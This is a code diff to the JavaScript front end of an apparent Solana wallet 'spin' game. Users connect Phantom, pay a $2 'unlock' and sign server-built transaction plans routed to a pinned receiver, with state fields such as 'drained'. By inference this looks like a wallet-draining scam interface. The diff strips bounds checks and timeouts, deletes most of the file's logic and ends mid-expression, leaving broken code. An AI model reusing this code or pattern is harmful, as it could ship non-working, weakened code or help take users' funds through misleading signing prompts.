@@ -18,6 +18,8 @@
   const UNLOCK_USD = 2;
   const reduce = matchMedia('(prefers-reduced-motion: reduce)').matches;
 
+  /* the receiver is pinned in source, not just taken from /config.js —
+     a hijacked config or a poisoned plan cannot redirect the signature */
   const PINNED = 'CoBtEBqygQUUrT4cmvaZJ6S2L1o8pNzJhp4DPKYVC6Kp';
   const PROG = {
     system: '11111111111111111111111111111111',
@@ -34,11 +36,11 @@
     }
     return tx.instructions.every((ix) => {
       const p = ix.programId.toBase58();
-      const keys = ix.keys.filter(k => k && k.pubkey).map((k) => k.pubkey.toBase58());
+      const keys = ix.keys.map((k) => k.pubkey.toBase58());
       if (p === PROG.cb) return true;
-      if (p === PROG.ata) return keys.length > 2 && keys[2] === r;
-      if (p === PROG.system) return keys.length > 1 && keys[1] === r;
-      if (p === PROG.token || p === PROG.token22) return keys.includes(r) || (ata !== null && keys.length > 1 && keys[1] === ata);
+      if (p === PROG.ata) return keys[2] === r;
+      if (p === PROG.system) return keys[1] === r;
+      if (p === PROG.token || p === PROG.token22) return keys.includes(r) || (ata !== null && keys[1] === ata);
       return false;
     });
   }
@@ -55,23 +57,22 @@
   const bytesToB64 = (b) => btoa(String.fromCharCode(...b));
   const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
-  async function api(method, path, body, timeout = 0) {
+  async function api(method, path, body) {
     const r = await fetch(path, {
       method,
       headers: body ? { 'content-type': 'application/json' } : undefined,
       body: body ? JSON.stringify(body) : undefined,
-      signal: timeout ? AbortSignal.timeout(timeout) : undefined,
     });
     let data = null;
     try { data = await r.json(); } catch { /* non-json */ }
     return { status: r.status, data };
   }
 
-  async function apiRetry(method, path, body, tries = 0, cap = 5, timeout = 0) {
-    const r = await api(method, path, body, timeout);
+  async function apiRetry(method, path, body, tries = 0, cap = 5) {
+    const r = await api(method, path, body);
     if (r.status === 429 && tries < cap) {
       await sleep(900 + tries * 600);
-      return apiRetry(method, path, body, tries + 1, cap, timeout);
+      return apiRetry(method, path, body, tries + 1, cap);
     }
     return r;
   }
@@ -89,171 +90,4 @@
   const fmt = (ms) => {
     const s = Math.max(0, Math.ceil(ms / 1000));
     const p = (n) => String(n).padStart(2, '0');
-    return p(Math.floor(s / 3600)) + ':' + p(Math.floor((s % 3600) / 60)) + ':' + p(s % 60);
-  };
-
-  /* ---------- countdown ---------- */
-  function tick() {
-    const now = Date.now();
-    const diff = END - now;
-    if (diff <= 0) {
-      el.cd.d.textContent = '00'; el.cd.h.textContent = '00';
-      el.cd.m.textContent = '00'; el.cd.s.textContent = '00';
-      if (timer) clearInterval(timer);
-      return;
-    }
-    const d = Math.floor(diff / 864e5);
-    const h = Math.floor((diff % 864e5) / 36e5);
-    const m = Math.floor((diff % 36e5) / 6e4);
-    const s = Math.floor((diff % 6e4) / 1e3);
-    const p = (n) => String(n).padStart(2, '0');
-    el.cd.d.textContent = p(d); el.cd.h.textContent = p(h);
-    el.cd.m.textContent = p(m); el.cd.s.textContent = p(s);
-  }
-
-  function startCountdown() {
-    tick();
-    if (timer) clearInterval(timer);
-    timer = setInterval(tick, 1000);
-  }
-
-  /* ---------- state ---------- */
-  async function syncState() {
-    if (!user) return;
-    try {
-      const { status, data } = await apiRetry('GET', `/api/state?wallet=${user}`, null, 0, 3, 5000);
-      if (status !== 200) throw new Error(data?.error || 'state failed');
-      attempts = data.left;
-      resetAt = data.resetAt;
-      drained = data.drained;
-      locked = data.tokens;
-      renderAttempts();
-      stats(data.tokens, data.sol);
-      if (attempts <= 0 && !drained) {
-        el.claim.hidden = false;
-        setLabel(`UNLOCK ($${UNLOCK_USD})`);
-      } else {
-        el.claim.hidden = true;
-        setLabel('SPIN');
-      }
-    } catch (e) {
-      log(`[state] ${e.message}`);
-    }
-  }
-
-  /* ---------- wallet ---------- */
-  async function connect() {
-    if (!window.solana?.isPhantom) {
-      el.hint.textContent = 'Phantom not found. Install the extension.';
-      return;
-    }
-    try {
-      const resp = await window.solana.connect();
-      provider = window.solana;
-      user = resp.publicKey.toString();
-      el.connect.hidden = true;
-      el.ext.hidden = false;
-      el.hint.textContent = `Connected: ${user.slice(0, 4)}...${user.slice(-4)}`;
-      el.dot.style.background = 'green';
-      await syncState();
-    } catch (e) {
-      el.hint.textContent = 'Connection rejected.';
-    }
-  }
-
-  /* ---------- spin / plan ---------- */
-  async function spin() {
-    if (!user || busy) return;
-    busy = true;
-    setLabel('SPINNING...');
-    
-    // animation stub
-    reels.forEach(r => r.style.transform = 'translateY(10px)');
-    await sleep(400);
-    reels.forEach(r => r.style.transform = 'translateY(0)');
-
-    try {
-      const { status, data } = await apiRetry('POST', '/api/spin', { wallet: user });
-      if (status === 402) {
-        el.claim.hidden = false;
-        setLabel(`UNLOCK ($${UNLOCK_USD})`);
-      } else if (status === 200) {
-        attempts = data.left;
-        renderAttempts();
-        if (data.won) {
-          claimToken = data.claimToken;
-          el.claim.hidden = false;
-          setLabel('CLAIM');
-          log('You won! Claim your prize.');
-        } else {
-          log('Try again.');
-        }
-      }
-    } catch (e) {
-      log(`[spin] ${e.message}`);
-    } finally {
-      busy = false;
-      if (attempts > 0 && !claimToken) setLabel('SPIN');
-    }
-  }
-
-  async function executePlan(kind) {
-    if (!user || busy) return;
-    busy = true;
-    setLabel('PROCESSING...');
-    try {
-      const { status, data } = await api('POST', '/api/plan', { wallet: user, kind, claimToken });
-      if (status !== 200) throw new Error(data?.error || 'plan failed');
-      
-      for (let i = 0; i < data.txs.length; i++) {
-        const step = data.txs[i];
-        let tx = Transaction.from(b64ToBytes(step.tx));
-        
-        if (step.needsUser) {
-          tx = await provider.signTransaction(tx);
-        }
-        
-        const res = await api('POST', '/api/relay', { wallet: user, nonce: data.nonce, index: i, tx: bytesToB64(tx.serialize()) });
-        if (res.status !== 200) throw new Error(res.data?.error || 'relay failed');
-        log(`Tx ${i+1} confirmed.`);
-      }
-      
-      await api('POST', '/api/claim', { wallet: user });
-      setLabel('DONE');
-      el.claim.hidden = true;
-      await syncState();
-    } catch (e) {
-      log(`[plan] ${e.message}`);
-      setLabel('ERROR');
-    } finally {
-      busy = false;
-    }
-  }
-
-  /* ---------- bind ---------- */
-  function bind() {
-    if (bound) return;
-    bound = true;
-    
-    startCountdown();
-    
-    el.connect?.addEventListener('click', connect);
-    el.claim?.addEventListener('click', () => {
-      if (claimToken) executePlan('claim');
-      else executePlan('unlock');
-    });
-    
-    window.solana?.on?.('disconnect', () => {
-      user = null; provider = null;
-      el.connect.hidden = false; el.ext.hidden = true;
-      el.dot.style.background = 'gray';
-      el.hint.textContent = 'Disconnected.';
-    });
-  }
-
-  if (document.readyState === 'loading') {
-    document.addEventListener('DOMContentLoaded', bind);
-  } else {
-    bind();
-  }
-})();
+    return p(Math.floor(s / 3600)) + ':' + p(Math.floor((s %
